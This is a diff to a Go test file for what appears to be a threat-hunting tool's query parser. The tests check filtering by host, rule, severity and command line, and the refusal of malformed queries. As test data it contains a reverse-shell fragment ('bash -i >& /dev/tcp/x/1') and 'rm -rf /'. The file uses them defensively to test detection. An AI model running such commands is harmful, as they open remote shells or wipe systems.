@@ -12,17 +12,27 @@ func TestParseHuntQueryForms(t *testing.T) {
 	for q, want := range map[string]map[string]string{
 		"host:web rule:ransom":        {"host": "web", "rule": "ransom"},
 		"host: web rule: ransom":      {"host": "web", "rule": "ransom"},
-		"rule: host:web":              {"host": "web"},
-		"severity:":                   {},
 		`cmdline: "/dev/tcp" exe:sh`:  {"cmdline": "/dev/tcp", "exe": "sh"},
 		"cmdline: http://example.com": {"cmdline": "http://example.com"},
+		`cmdline:"bash -i" host:web`:  {"cmdline": "bash -i", "host": "web"},
+		`cmdline: 'rm -rf /'`:         {"cmdline": "rm -rf /"},
+		`cmdline:don't host:a`:        {"cmdline": "don't", "host": "a"},
+		"":                            {},
 	} {
-		if got := parseHuntQuery(q); !reflect.DeepEqual(got, want) {
-			t.Errorf("parseHuntQuery(%q) = %v, want %v", q, got, want)
+		if got, err := parseHuntQuery(q); err != nil || !reflect.DeepEqual(got, want) {
+			t.Errorf("parseHuntQuery(%q) = %v %v, want %v", q, got, err, want)
+		}
+	}
+	// What used to be skipped, which widened the hunt, is now refused.
+	for _, q := range []string{"process", "host:web ransomware", "user:root", "host:web sevrity:high", "rule: host:web", "severity:", `host:""`, "host:a host:b", "cmdline:bash -i"} {
+		if got, err := parseHuntQuery(q); err == nil {
+			t.Errorf("parseHuntQuery(%q) = %v, want an error", q, got)
 		}
 	}
 	f := Finding{Evidence: Event{Command: "bash -i >& /dev/tcp/x/1"}}
-	if !matchHunt(f, parseHuntQuery("cmdline:/dev/tcp")) || matchHunt(f, parseHuntQuery("cmdline:netcat")) {
+	yes, _ := parseHuntQuery("cmdline:/dev/tcp")
+	no, _ := parseHuntQuery("cmdline:netcat")
+	if !matchHunt(f, yes) || matchHunt(f, no) {
 		t.Error("cmdline: must filter findings")
 	}
 }
@@ -57,5 +67,30 @@ console.log([
 	}
 	if got, want := strings.TrimSpace(string(out)), "critical,high,medium,low,info|—|2026-01-02 03:04:05 UTC|70 critical"; got != want {
 		t.Errorf("got %q, want %q", got, want)
+	}
+}
+
+// rule: and severity: are properties of findings: a hunt that asks for one must not return every process and
+// connection alongside.
+func TestHuntProcessAndNetworkHonourFilters(t *testing.T) {
+	e, n := Event{Host: "web", Executable: "/bin/sh"}, NetworkEvent{Host: "web"}
+	for q, want := range map[string][2]bool{
+		"":                     {true, true},
+		"host:web":             {true, true},
+		"host:db":              {false, false},
+		"host:web exe:sh":      {true, false},
+		"exe:sh":               {true, false},
+		"rule:ransom":          {false, false},
+		"severity:high":        {false, false},
+		"host:web rule:ransom": {false, false},
+		"cmdline:x":            {false, false},
+	} {
+		f, err := parseHuntQuery(q)
+		if err != nil {
+			t.Fatalf("%q: %v", q, err)
+		}
+		if got := [2]bool{matchHuntEvent(e, f), matchHuntNetwork(n, f)}; got != want {
+			t.Errorf("%q: process, network = %v, want %v", q, got, want)
+		}
 	}
 }
